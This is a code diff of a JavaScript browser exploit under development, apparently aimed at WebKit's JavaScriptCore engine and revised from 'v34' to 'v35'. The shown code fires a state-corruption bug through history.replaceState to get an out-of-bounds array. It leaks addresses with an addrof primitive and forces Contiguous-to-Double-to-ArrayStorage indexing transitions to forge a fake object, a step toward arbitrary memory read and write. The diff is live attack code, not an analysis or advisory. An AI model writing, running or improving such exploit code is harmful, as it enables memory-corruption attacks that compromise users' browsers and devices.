@@ -443,21 +443,25 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BOUNDARY SCAN + DOUBLE TRANSITION (v34) ---
-    // v33: OOB is entirely zeroed mmap EXCEPT idx=0x50000 (val=0, type=number).
-    // Target butterflies NOT in OOB range. MC SSV doesn't trigger corruption.
+    // --- CLEAN TRANSITION + DOUBLE→ARRAYSTORAGE FAKEOBJ (v35) ---
+    // v34: Transition rejected when object at OOB[0x10000].
+    // JSC DOES scan publicLength during Contiguous→Double transition.
     //
-    // This version:
-    // 1. Dense scan around idx=0x50000 to map what's at the mmap boundary
-    // 2. Try Contiguous→Double transition on corrupted array
-    //    If vectorLength < publicLength, JSC only checks vectorLength elements
-    //    during transition → objects at OOB indices are unchecked → type confusion!
-    // 3. Use Double mode to write raw fake_addr bytes, then read as cell pointer
+    // NEW PLAN:
+    // 1. Fire SSV, DON'T put objects in OOB (keep OOB zeroed/empty)
+    // 2. Clear all objects from in-bounds (0-0xFFFF)
+    // 3. Transition to Double → should succeed (OOB is empty holes)
+    // 4. In Double mode, write fake_addr raw bits to OOB
+    // 5. Trigger Double→ArrayStorage transition (string property)
+    //    If JSC only re-encodes elements within vectorLength during this
+    //    transition, OOB data stays as raw IEEE754 bits (= fake_addr)
+    // 6. In ArrayStorage, OOB is read as JSValue → if bits = cell pointer → fakeobj!
+    //
+    // Also: scan ALL in-bounds positions for unexpected values/fake_addr
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
-
     function bitsToDouble(lo, hi) {
       _convU32[0] = lo; _convU32[1] = hi;
       return _convF64[0];
@@ -467,7 +471,7 @@ var arw = {
       return { lo: _convU32[0], hi: _convU32[1] };
     }
 
-    // Fire SSV
+    // Fire SSV (no pre-alloc targets to save memory)
     logger.info('Firing SSV...');
     var corrupted = null;
     for (var att = 0; att < 10; att++) {
@@ -495,133 +499,139 @@ var arw = {
         history.replaceState(null, '');
         if (c.length === 0x10000) continue;
         corrupted = c;
-        logger.info('SSV FIRED (att ' + (att+1) + ') len=0x' + corrupted.length.toString(16));
+        logger.info('FIRED (att ' + (att+1) + ') len=0x' + corrupted.length.toString(16));
         break;
       } catch(e) { continue; }
       await new Promise(function(r) { setTimeout(r, 200); });
     }
     if (!corrupted) throw new Error('SSV failed 10 attempts');
 
-    // 1. Dense scan around 0x50000 (last 256 indices before limit)
-    logger.info('=== Dense scan 0x4FF00-0x50001 ===');
-    var boundaryHits = [];
-    for (var di = 0x4FF00; di < 0x50001; di++) {
-      var dv = corrupted[di];
-      if (dv !== undefined) {
-        var info = 'idx=0x' + di.toString(16) + ' type=' + typeof dv;
-        if (typeof dv === 'number') {
-          var bits = doubleBits(dv);
-          info += ' lo=0x' + bits.lo.toString(16) + ' hi=0x' + bits.hi.toString(16);
-          if (isNaN(dv)) info += '(NaN)';
-        } else if (typeof dv === 'object' && dv !== null) {
-          info += ' isArr=' + Array.isArray(dv);
-          try { info += ' addr=' + addrof(dv)[0].toString(16); } catch(e) {}
+    // 1. Quick scan: any in-bounds position with unexpected type?
+    logger.info('Scanning in-bounds for anomalies...');
+    var anomalies = 0;
+    for (var si2 = 3; si2 < 0x10000; si2++) {
+      var sv = corrupted[si2];
+      if (sv !== undefined) {
+        anomalies++;
+        if (anomalies <= 3) {
+          logger.debug('anomaly idx=' + si2 + ' type=' + typeof sv +
+            (typeof sv === 'number' ? ' val=' + sv : ''));
         }
-        boundaryHits.push(info);
       }
     }
-    if (boundaryHits.length === 0) {
-      logger.info('No non-undefined values in boundary region');
-    } else {
-      logger.info(boundaryHits.length + ' hits in boundary:');
-      for (var bh = 0; bh < Math.min(boundaryHits.length, 15); bh++) {
-        logger.info(boundaryHits[bh]);
-      }
-    }
+    logger.info('In-bounds anomalies (3..0xFFFF non-undef): ' + anomalies);
 
-    // 2. Test Contiguous→Double transition
-    // Key question: does JSC check vectorLength or publicLength during transition?
-    // If vectorLength (0x10000) is used, objects at OOB indices survive unchecked.
-    logger.info('=== Contiguous→Double transition test ===');
+    // 2. CLEAN transition: NO objects in OOB
+    logger.info('=== Clean Contiguous→Double transition ===');
 
-    // Save references before deleting
+    // Save spray ref for later
     var savedSpray = corrupted[0];
-    var savedObj = corrupted[1];
-    var savedRef = corrupted[2];
 
-    // First: write an object to OOB BEFORE transitioning
-    corrupted[0x10000] = arw.victim; // store DataView at OOB
-
-    // Delete all object values in valid region to allow transition
+    // Clear ALL object values from in-bounds
     for (var ci = 0; ci < 0x10000; ci++) {
-      if (corrupted[ci] !== undefined && typeof corrupted[ci] === 'object') {
-        corrupted[ci] = 0; // replace with number
+      var cv = corrupted[ci];
+      if (cv !== undefined && typeof cv !== 'number') {
+        corrupted[ci] = ci; // replace with index number
       }
     }
-
-    // Now try to trigger Contiguous → Double
-    logger.info('Triggering transition with 1.1...');
+    // Also set control value to a number
     corrupted[0] = 1.1;
+    logger.info('Cleared objects, set [0]=1.1');
 
-    // Check if transition happened by reading OOB
-    var oobVal = corrupted[0x10000];
-    var oobType = typeof oobVal;
-    logger.info('After transition: corrupted[0x10000] type=' + oobType);
+    // Check a value to see if mode changed
+    var preCheck = corrupted[1];
+    logger.info('Pre-check: [1] type=' + typeof preCheck + ' val=' + preCheck);
+
+    // Write 1.1 again to ensure transition attempt
+    corrupted[1] = 2.2;
+    corrupted[2] = 3.3;
+
+    // Now check if we're in Double mode
+    // In Contiguous: writing int 42 → reading back gives 42 (number)
+    // In Double: writing int 42 → reading back gives 42.0 (also number)
+    // Distinction: write NaN → Contiguous stores the JSValue for NaN (canonical)
+    //              In Double mode, NaN is stored as raw IEEE754 bits
+    // Better test: read OOB — in Contiguous, zeroed bytes = undefined (empty slot)
+    //              In Double, zeroed bytes = 0.0 (the number 0)
+    var oobTest = corrupted[0x10000];
+    var oobType = typeof oobTest;
+    logger.info('OOB[0x10000] after transition: type=' + oobType +
+      (oobType === 'number' ? ' val=' + oobTest : ''));
 
     if (oobType === 'number') {
-      // If Double mode: raw IEEE754 bits are the former cell pointer bytes
-      var oobBits = doubleBits(oobVal);
-      logger.info('OOB bits: lo=0x' + oobBits.lo.toString(16) + ' hi=0x' + oobBits.hi.toString(16));
+      logger.info('DOUBLE MODE CONFIRMED! OOB reads as 0.0 (not undefined)');
 
-      // The raw bytes at butterfly[0x10000] should be arw.victim's cell pointer
-      // In Double mode, these bytes are read as IEEE754 → the double value encodes the pointer
-      var victimAddr = new Int64(oobBits.lo, oobBits.hi);
-      logger.info('Leaked ptr: ' + victimAddr.toString(16));
-      logger.info('Known victim: ' + victim_addr.toString(16));
-      if (victimAddr.eq(victim_addr)) {
-        logger.info('POINTER LEAK CONFIRMED!');
-      }
-
-      // 3. FAKEOBJ ATTEMPT: Write fake_addr as double, read as cell pointer
-      // In Double mode: corrupted[0x10001] = double → stores IEEE754 bits
-      // We want the raw bytes to be fake_addr (a cell pointer)
-      // fake_addr as double: bitsToDouble(fake_addr.lo, fake_addr.hi)
+      // 3. Write fake_addr raw bits to OOB as a double
       var fakeDouble = bitsToDouble(fake_addr.lo, fake_addr.hi);
       corrupted[0x10001] = fakeDouble;
-      logger.info('Wrote fake_addr as double to [0x10001]');
+      logger.info('Wrote fake_addr bits to [0x10001]');
 
-      // Now: if we can read [0x10001] in Contiguous mode, it would be fakeobj!
-      // Try: does corrupted still treat [0x10001] as an object sometimes?
-      // In pure Double mode, all reads return numbers. We need a type confusion.
+      // Verify: read back in Double mode
+      var rb = corrupted[0x10001];
+      var rbBits = doubleBits(rb);
+      logger.info('Double readback: lo=0x' + rbBits.lo.toString(16) +
+        ' hi=0x' + rbBits.hi.toString(16) +
+        (rbBits.lo === fake_addr.lo && rbBits.hi === fake_addr.hi ? ' MATCH' : ' MISMATCH'));
 
-      // Check if corrupted has mixed mode (Contiguous at some indices, Double at others)
-      // by reading the value back
-      var readBack = corrupted[0x10001];
-      logger.info('Read back: type=' + typeof readBack);
-      if (typeof readBack === 'object' && readBack !== null) {
-        logger.info('FAKEOBJ SUCCESS! Got object from double write!');
+      // 4. Trigger Double → ArrayStorage transition
+      // Setting a non-numeric property on the array triggers this
+      logger.info('Triggering Double→ArrayStorage...');
+      corrupted.x = 'trigger';
+
+      // 5. Check OOB in ArrayStorage mode
+      var asOob = corrupted[0x10001];
+      var asType = typeof asOob;
+      logger.info('ArrayStorage OOB[0x10001]: type=' + asType);
+
+      if (asType === 'object' && asOob !== null) {
+        logger.info('FAKEOBJ SUCCESS!!! Got object from raw bits!');
         try {
-          var faddr = addrof(readBack);
-          logger.info('fakeobj addr: ' + faddr[0].toString(16));
+          var fa = addrof(asOob);
+          logger.info('fakeobj addr: ' + fa[0].toString(16));
+          logger.info('expected:     ' + fake_addr.toString(16));
         } catch(e) {
-          logger.info('fakeobj addrof error: ' + e.message);
+          logger.info('addrof err: ' + e.message);
         }
-      } else if (typeof readBack === 'number') {
-        var rbBits = doubleBits(readBack);
-        logger.info('Read back as number: lo=0x' + rbBits.lo.toString(16) + ' hi=0x' + rbBits.hi.toString(16));
-        // Check if bits match what we wrote
-        if (rbBits.lo === fake_addr.lo && rbBits.hi === fake_addr.hi) {
-          logger.info('Bits match - confirmed Double mode');
+      } else if (asType === 'number') {
+        var asBits = doubleBits(asOob);
+        logger.info('Still number: lo=0x' + asBits.lo.toString(16) +
+          ' hi=0x' + asBits.hi.toString(16));
+
+        // Check if DoubleEncodeOffset was added
+        // Original bits: fake_addr (lo, hi)
+        // After re-encode: lo unchanged, hi += 0x00020000
+        var expectedHi = (fake_addr.hi + 0x00020000) >>> 0;
+        if (asBits.hi === expectedHi && asBits.lo === fake_addr.lo) {
+          logger.info('DoubleEncodeOffset was ADDED to OOB — transition re-encoded OOB');
         }
+      } else if (asType === 'undefined') {
+        logger.info('OOB became undefined in ArrayStorage');
       }
 
-    } else if (oobType === 'object') {
-      logger.info('Still Contiguous mode - transition was rejected');
-      logger.info('OOB[0x10000] is still arw.victim: ' + (oobVal === arw.victim));
-    } else {
-      logger.info('Unexpected: OOB type=' + oobType + ' val=' + oobVal);
+      // Also test: what about reading in-bounds?
+      var asInBound = corrupted[0];
+      logger.info('ArrayStorage [0]: type=' + typeof asInBound +
+        ' val=' + asInBound);
+
+    } else if (oobType === 'undefined') {
+      logger.info('Still Contiguous (OOB=undefined). Transition failed or not triggered.');
+
+      // The corrupted array might not transition because it has holes.
+      // Try: fill some OOB with numbers to eliminate holes
+      logger.info('Trying: fill OOB with 0.0 to remove holes...');
+      for (var fi = 0x10000; fi < 0x10010; fi++) {
+        corrupted[fi] = 0.0;
+      }
+      var fi2Check = corrupted[0x10000];
+      logger.info('After fill: [0x10000] type=' + typeof fi2Check + ' val=' + fi2Check);
+
+      // Check if writing doubles to OOB changes the mode
+      corrupted[0x10010] = 1.1;
+      var oobD = corrupted[0x10010];
+      logger.info('[0x10010] type=' + typeof oobD + ' val=' + oobD);
     }
 
-    // 4. Check the corrupted array's indexing type
-    // In Contiguous mode: writing 1.1 is stored as double JSValue
-    // In Double mode: writing 1.1 is stored as raw IEEE754
-    // We can distinguish by checking: corrupted[0] === 1.1 (always true)
-    // but: writing an INT then reading shows the difference
-    corrupted[1] = 42;
-    var check = corrupted[1];
-    logger.info('Mode check: wrote 42, read back type=' + typeof check + ' val=' + check);
-
-    throw new Error('v34 boundary+transition diagnostic complete');
+    throw new Error('v35 clean transition diagnostic complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
